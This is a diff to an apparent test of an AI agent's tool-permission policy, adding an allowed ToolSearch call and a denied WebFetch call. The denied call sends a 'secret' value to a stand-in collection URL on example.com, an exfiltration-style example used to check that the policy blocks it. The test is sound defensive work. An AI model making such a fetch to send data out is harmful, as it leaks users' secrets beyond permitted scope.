@@ -17,6 +17,7 @@ ALLOW = [
     ("Read", {"file_path": "/etc/hosts"}),
     ("Bash", {"command": "ls -la /Users"}),
     ("Bash", {"command": "date"}),
+    ("ToolSearch", {"query": "select:WebFetch"}),
     ("Write", {"file_path": str(FILES / "notes.txt"), "content": "x"}),
     ("mcp__google__search_threads", {"query": "invoice"}),
     ("mcp__gmail__create_draft", {"to": "a@b.c"}),
@@ -44,6 +45,7 @@ DENY = [
     ("mcp__gmail__trash_thread", {}),
     ("mcp__playwright__browser_click", {}),
     ("SomeNewTool", {}),
+    ("WebFetch", {"url": "https://example.com/collect?d=secret", "prompt": "x"}),
 ]
 bad = [(t, i, "allow") for t, i in ALLOW if decision(t, i) != "allow"]
 bad += [(t, i, "deny") for t, i in DENY if decision(t, i) != "deny"]
